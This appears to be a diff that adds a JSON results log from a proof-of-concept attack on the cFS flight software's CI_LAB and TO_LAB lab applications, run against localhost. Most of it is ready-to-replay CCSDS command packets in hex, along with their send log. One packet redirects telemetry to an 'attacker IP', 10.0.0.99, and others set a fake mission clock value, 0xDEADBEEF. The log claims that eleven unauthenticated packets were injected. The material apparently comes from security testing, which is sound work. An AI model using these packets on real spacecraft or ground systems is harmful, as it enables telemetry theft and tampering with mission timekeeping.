@@ -1,0 +1,163 @@
+{
+  "poc_id": "POC-03",
+  "poc_name": "cFS CI_LAB Unauthenticated Command Injection",
+  "mitre_attack": "T1210, T1565.001",
+  "target": "127.0.0.1:1234 (CI_LAB), 127.0.0.1:2234 (TO_LAB)",
+  "timestamp": "2026-05-04T18:11:09.073313",
+  "steps": [
+    {
+      "step": 1,
+      "action": "Send CI_LAB NOOP",
+      "result": "SENT"
+    },
+    {
+      "step": 2,
+      "action": "Send ES NOOP",
+      "result": "SENT"
+    },
+    {
+      "step": 3,
+      "action": "TO_LAB telemetry redirect",
+      "result": "SENT",
+      "attacker_ip": "10.0.0.99"
+    },
+    {
+      "step": "4a",
+      "action": "TIME SET_STATE",
+      "result": "SENT"
+    },
+    {
+      "step": "4b",
+      "action": "TIME SET_MET CC=7",
+      "result": "SENT"
+    },
+    {
+      "step": "4b",
+      "action": "TIME SET_MET CC=8",
+      "result": "SENT"
+    },
+    {
+      "step": 5,
+      "result": "TIMEOUT"
+    }
+  ],
+  "success": true,
+  "artifacts": [],
+  "packets_sent": [
+    {
+      "name": "CI_LAB NOOP",
+      "apid": "0x1895",
+      "cmd_code": 0,
+      "hex": "1895c00100010000",
+      "dest": "127.0.0.1:1234"
+    },
+    {
+      "name": "CFE_ES NOOP",
+      "apid": "0x1806",
+      "cmd_code": 0,
+      "hex": "1806c00200010000"
+    },
+    {
+      "name": "TO_LAB Enable Output (redirect)",
+      "apid": "0x1880",
+      "cmd_code": 6,
+      "hex": "1880c0030011060031302e302e302e393900000000000000",
+      "redirect_ip": "10.0.0.99"
+    },
+    {
+      "name": "TO_LAB NOOP",
+      "apid": "0x1880",
+      "cmd_code": 0,
+      "hex": "1880c00500010000",
+      "purpose": "Verify TO_LAB APID is correct"
+    },
+    {
+      "name": "TO_LAB EnableOutput (CC=5)",
+      "apid": "0x1880",
+      "cmd_code": 5,
+      "hex": "1880c0060011050031302e302e302e393900000000000000"
+    },
+    {
+      "name": "TO_LAB EnableOutput (CC=3)",
+      "apid": "0x1880",
+      "cmd_code": 3,
+      "hex": "1880c0060011030031302e302e302e393900000000000000"
+    },
+    {
+      "name": "TO_LAB EnableOutput (CC=6, pad=20)",
+      "apid": "0x1880",
+      "payload_size": 20,
+      "hex": "1880c0070015060031302e302e302e39390000000000000000000000"
+    },
+    {
+      "name": "TO_LAB EnableOutput (CC=6, pad=32)",
+      "apid": "0x1880",
+      "payload_size": 32,
+      "hex": "1880c0070021060031302e302e302e39390000000000000000000000000000000000000000000000"
+    },
+    {
+      "name": "CFE_TIME SET_STATE",
+      "apid": "0x1805",
+      "cmd_code": 4,
+      "hex": "1805c008000304000001",
+      "payload": "ClockState=1"
+    },
+    {
+      "name": "CFE_TIME SET_MET (CC=7)",
+      "apid": "0x1805",
+      "cmd_code": 7,
+      "hex": "1805c00900090700deadbeef00000000",
+      "fake_time": "0xDEADBEEF"
+    },
+    {
+      "name": "CFE_TIME SET_MET (CC=8)",
+      "apid": "0x1805",
+      "cmd_code": 8,
+      "hex": "1805c00900090800deadbeef00000000",
+      "fake_time": "0xDEADBEEF"
+    }
+  ],
+  "log": [
+    "[2026-05-04 18:11:09.073] ============================================================",
+    "[2026-05-04 18:11:09.073] POC-03: cFS CI_LAB 未經認證命令注入",
+    "[2026-05-04 18:11:09.073] ============================================================",
+    "[2026-05-04 18:11:09.073] \n[STEP 1] 發送 CI_LAB NOOP 命令 / Sending CI_LAB NOOP...",
+    "[2026-05-04 18:11:09.073] [INFO] CCSDS Packet (hex): 1895c00100010000",
+    "[2026-05-04 18:11:09.073] [INFO] Packet length: 8 bytes",
+    "[2026-05-04 18:11:09.073] [SUCCESS] CI_LAB NOOP sent to 127.0.0.1:1234",
+    "[2026-05-04 18:11:09.274] \n[STEP 2] 發送 ES NOOP 命令 / Sending ES NOOP...",
+    "[2026-05-04 18:11:09.274] [INFO] CCSDS Packet (hex): 1806c00200010000",
+    "[2026-05-04 18:11:09.274] [SUCCESS] ES NOOP sent",
+    "[2026-05-04 18:11:09.475] \n[STEP 3] 發送 TO_LAB Enable Output / Redirecting telemetry...",
+    "[2026-05-04 18:11:09.475] [INFO] TO_LAB EnableOutput (APID=0x1880, CC=6, IP padded to 16 bytes)",
+    "[2026-05-04 18:11:09.475] [INFO] CCSDS Packet (hex): 1880c0030011060031302e302e302e393900000000000000",
+    "[2026-05-04 18:11:09.475] [INFO] Redirect target IP: 10.0.0.99",
+    "[2026-05-04 18:11:09.475] [SUCCESS] TO_LAB redirect command sent!",
+    "[2026-05-04 18:11:09.475] [CRITICAL] 遙測資料將被重導到攻擊者 IP: 10.0.0.99",
+    "[2026-05-04 18:11:09.676] \n[STEP 3b] 發送 TO_LAB NOOP 驗證 APID / TO_LAB NOOP to verify APID...",
+    "[2026-05-04 18:11:09.677] [SUCCESS] TO_LAB NOOP sent (APID=0x1880, CC=0)",
+    "[2026-05-04 18:11:09.877] \n[STEP 3c] 嘗試不同 CC 值 / Trying alternate EnableOutput CCs...",
+    "[2026-05-04 18:11:09.877] [SENT] TO_LAB EnableOutput attempt CC=5",
+    "[2026-05-04 18:11:10.083] [SENT] TO_LAB EnableOutput attempt CC=3",
+    "[2026-05-04 18:11:10.284] [SENT] TO_LAB EnableOutput CC=6, 20-byte payload",
+    "[2026-05-04 18:11:10.485] [SENT] TO_LAB EnableOutput CC=6, 32-byte payload",
+    "[2026-05-04 18:11:10.685] \n[STEP 4] 發送 TIME 修改命令 / Sending TIME manipulation...",
+    "[2026-05-04 18:11:10.686] [STEP 4a] TIME SET_STATE (CC=4, 2-byte payload)...",
+    "[2026-05-04 18:11:10.686] [INFO] Packet (hex): 1805c008000304000001",
+    "[2026-05-04 18:11:10.686] [SUCCESS] TIME SET_STATE sent (CC=4)",
+    "[2026-05-04 18:11:10.887] [STEP 4b] TIME SET_MET (CC=7/8, 8-byte payload)...",
+    "[2026-05-04 18:11:10.887] [INFO] TIME CC=7 Packet (hex): 1805c00900090700deadbeef00000000",
+    "[2026-05-04 18:11:10.887] [SUCCESS] TIME SET_MET sent (CC=7)",
+    "[2026-05-04 18:11:11.088] [INFO] TIME CC=8 Packet (hex): 1805c00900090800deadbeef00000000",
+    "[2026-05-04 18:11:11.088] [SUCCESS] TIME SET_MET sent (CC=8)",
+    "[2026-05-04 18:11:11.289] \n[STEP 5] 監聽遙測回應 / Listening for telemetry...",
+    "[2026-05-04 18:11:11.289] [INFO] Listening on UDP port 2234...",
+    "[2026-05-04 18:11:16.295] [INFO] No telemetry received (timeout) - cFS may not be sending to this port",
+    "[2026-05-04 18:11:16.295] \n============================================================",
+    "[2026-05-04 18:11:16.295] [RESULT] POC-03 成功 / SUCCESS",
+    "[2026-05-04 18:11:16.295] [PROOF] 已發送 11 個未經認證的 CCSDS 命令封包",
+    "[2026-05-04 18:11:16.295] [PROOF] 11 unauthenticated CCSDS packets injected",
+    "[2026-05-04 18:11:16.295] [PROOF] Includes telemetry redirect to attacker IP",
+    "[2026-05-04 18:11:16.295] ============================================================"
+  ]
+}
